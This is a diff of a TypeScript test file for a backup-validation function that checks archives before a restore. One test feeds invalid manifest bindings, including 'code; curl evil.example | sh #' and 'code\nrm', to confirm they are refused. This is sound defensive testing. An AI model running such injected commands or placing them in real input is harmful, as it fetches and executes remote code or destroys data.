@@ -1,7 +1,7 @@
 import { createHash } from "node:crypto";
 import { describe, expect, it } from "vitest";
 import { checkBackup } from "../src/backup-check.ts";
-import type { BackupArchive, BackupArchiveEntry } from "../src/ports.ts";
+import type { BackupArchive, BackupArchiveEntry, RefusedRow } from "../src/ports.ts";
 
 // SHIP-345.4, ADR 0032, step 1: a backup is read and checked before anything is written. Every refusal is
 // restore.invalid_backup with its reason, the entry's path and the exact problem, and never shows the key.
@@ -66,6 +66,7 @@ function parts(change: (parts: Parts) => void = () => undefined): Parts {
 			revision: "",
 			project: { uid: UID },
 			files: listed,
+			skipped: [],
 		},
 		runtime,
 		files,
@@ -114,8 +115,14 @@ function archiveOf(p: Parts): BackupArchive {
 	};
 }
 
+/** A runtime store that can read every row back (the store's own tests say which it can't). */
+const store = (schema = 7, refused: readonly RefusedRow[] = []) => ({
+	schema,
+	refusedRows: async () => refused,
+});
+
 async function refusal(change: (p: Parts) => void, schema = 7) {
-	const checked = await checkBackup(archiveOf(parts(change)), schema);
+	const checked = await checkBackup(archiveOf(parts(change)), store(schema));
 	if (checked.ok) throw new Error("the backup passed");
 	expect(checked.error.code).toBe("restore.invalid_backup");
 	expect(JSON.stringify(checked.error)).not.toContain(Buffer.from(KEY).toString("hex"));
@@ -124,7 +131,7 @@ async function refusal(change: (p: Parts) => void, schema = 7) {
 
 describe("checking a backup before a restore (ADR 0032, step 1)", () => {
 	it("passes a whole backup and gives its files, folders, rows and key", async () => {
-		const checked = await checkBackup(archiveOf(parts()), 7);
+		const checked = await checkBackup(archiveOf(parts()), store());
 		if (!checked.ok) throw new Error(checked.error.message);
 		expect(checked.value.manifest.root).toBe("atlas");
 		expect(checked.value.files.map((file) => file.path).sort()).toStrictEqual([
@@ -144,7 +151,7 @@ describe("checking a backup before a restore (ADR 0032, step 1)", () => {
 					p.key = null;
 				}),
 			),
-			7,
+			store(),
 		);
 		expect(checked.ok && checked.value.key).toBeNull();
 	});
@@ -339,7 +346,7 @@ describe("checking a backup before a restore (ADR 0032, step 1)", () => {
 			[".shipfr/views/view-1-todo.md", "other"],
 			[".shipfr/reviews/ATL-1-r1.md", "review"],
 		] as const) {
-			const checked = await checkBackup(archiveOf(parts(listing(path, role, hook))), 7);
+			const checked = await checkBackup(archiveOf(parts(listing(path, role, hook))), store());
 			expect(checked.ok, `${path} as ${role}`).toBe(true);
 		}
 	});
@@ -410,7 +417,7 @@ describe("checking a backup before a restore (ADR 0032, step 1)", () => {
 			problem: "claim_epoch",
 		});
 		expect(await refusal(ahead(2, null))).toMatchObject({ problem: "claim_epoch" });
-		const passes = await checkBackup(archiveOf(parts(ahead(2, 2))), 7);
+		const passes = await checkBackup(archiveOf(parts(ahead(2, 2))), store());
 		expect(passes.ok).toBe(true);
 	});
 
@@ -438,7 +445,7 @@ describe("checking a backup before a restore (ADR 0032, step 1)", () => {
 	});
 
 	it("keeps each record's UID and ID from the bytes it read, so the report never reads the backup again (SHIP-345.5)", async () => {
-		const checked = await checkBackup(archiveOf(parts()), 7);
+		const checked = await checkBackup(archiveOf(parts()), store());
 		if (!checked.ok) throw new Error(checked.error.message);
 		expect([...checked.value.identities.values()]).toStrictEqual([
 			{ path: ".shipfr/project.md", uid: UID, id: null, issueUid: null, open: false },
@@ -459,7 +466,7 @@ describe("checking a backup before a restore (ADR 0032, step 1)", () => {
 					p.manifest.bindings = ["code", "web-app"];
 				}),
 			),
-			7,
+			store(),
 		);
 		expect(passed.ok).toBe(true);
 		for (const bad of ["code; curl evil.example | sh #", "Code", "", "a", "code\nrm"]) {
@@ -487,7 +494,7 @@ describe("checking a backup before a restore (ADR 0032, step 1)", () => {
 					];
 				}),
 			),
-			7,
+			store(),
 		);
 		expect(passed.ok).toBe(true);
 		for (const bad of [
